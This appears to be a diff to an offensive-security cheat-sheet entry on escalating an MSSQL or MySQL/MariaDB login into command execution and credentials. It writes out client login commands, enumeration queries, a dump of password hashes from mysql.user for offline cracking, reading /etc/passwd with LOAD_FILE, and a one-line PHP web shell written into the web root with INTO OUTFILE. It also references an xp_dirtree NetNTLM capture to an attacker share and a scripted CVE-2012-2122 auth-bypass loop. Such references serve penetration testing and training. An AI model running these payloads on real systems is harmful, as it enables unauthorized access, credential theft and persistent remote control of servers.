@@ -8,9 +8,9 @@ category: MSSQL and MySQL from a login
 platforms: [linux, network]
 services: [mssql, mysql]
 ports: [1433, 3306]
-tags: [mssql, mysql, xp_cmdshell, linked-servers, command-execution, impersonation, xp_dirtree, openrowset, file-read]
+tags: [mssql, mysql, mariadb, xp_cmdshell, linked-servers, command-execution, impersonation, xp_dirtree, openrowset, file-read, enumeration]
 attack: [T1190, T1059, T1078]
-summary: Once you have a database login, turn it into command execution and credentials. On MSSQL that means xp_cmdshell, impersonation and linked servers; on MySQL, reading files and writing a web shell. The database is often the shortest path from a weak credential to a shell.
+summary: Once you have a database login, turn it into command execution and credentials. On MSSQL that means xp_cmdshell, impersonation and linked servers; on MySQL/MariaDB, dumping the account hashes and reading or writing files. The database is often the shortest path from a weak credential to a shell.
 references:
   - The Hacker Recipes: MSSQL | https://www.thehacker.recipes/infra/protocols/mssql
   - HackTricks pentesting MSSQL | https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-mssql-microsoft-sql-server/index.html
@@ -63,16 +63,41 @@ EXEC xp_dirtree '\\YOUR_IP\share', 1, 1;                                 -- NetN
 
 When `xp_cmdshell` is off and you are sysadmin, Ole Automation (`sp_configure 'Ole Automation Procedures', 1` then `sp_OACreate`/`sp_OAMethod`) can write a web shell into a served directory instead.
 
-## MySQL
+## MySQL / MariaDB
 
-Read a local file and write a web shell into the document root (needs `FILE` and `secure_file_priv` empty — check with `SHOW VARIABLES LIKE 'secure_file_priv';`):
+MariaDB is a MySQL fork on the same port and wire protocol, so the `mysql` client drives both; newer installs also ship a `mariadb` client that is identical to use:
+
+```bash
+mysql -h TARGET -u root -p                 # prompts for the password
+mysql -h TARGET -u root -pPassword123      # inline — note there is NO space after -p
+mariadb -h TARGET -u root -p               # MariaDB's own client, same flags
+mysql -h TARGET -u root -p --skip-ssl      # if the TLS handshake is refused
+```
+
+Orient yourself, list the schema, then pull the account hashes:
 
 ```sql
+SELECT version(), user(), @@hostname, @@datadir;  -- '10.x-MariaDB' vs '8.x', who/where you are
+SHOW DATABASES;
+USE app;  SHOW TABLES;  DESCRIBE users;           -- schema of the interesting database
+SELECT * FROM users;                              -- dump a table
+SELECT user, host, authentication_string FROM mysql.user;  -- password hashes to crack offline
+SHOW GRANTS;                                      -- your privileges: look for FILE, ALL, GRANT OPTION
+```
+
+Read a local file and write a web shell into the document root (needs the `FILE` privilege and `secure_file_priv` empty):
+
+```sql
+SHOW VARIABLES LIKE 'secure_file_priv';    -- ''=anywhere, NULL=disabled, a path=only under there
 SELECT LOAD_FILE('/etc/passwd');
 SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE '/var/www/html/s.php';
 ```
 
-Old MySQL 5.6.x servers carried an auth-bypass (CVE-2012-2122): retrying the *same* valid-user login a few hundred times could be accepted on a comparison bug — worth a scripted loop against a legacy target.
+Client quirks worth knowing:
+
+- `-e "QUERY"` runs one query and exits (`mysql -h TARGET -u root -pPass -e "SHOW DATABASES;"`); interactively, end a statement with `;`, or `\G` for readable vertical output, and `\q` to quit.
+- On a **MariaDB** host you already have a shell on, root usually authenticates through the `unix_socket` plugin, so `sudo mysql` logs in with **no password at all** — a common local privilege escalation when you can run it as root.
+- Old MySQL 5.6.x servers carried an auth-bypass (CVE-2012-2122): retrying the *same* valid-user login a few hundred times could be accepted on a comparison bug — worth a scripted loop against a legacy target.
 
 ## Workflow
 
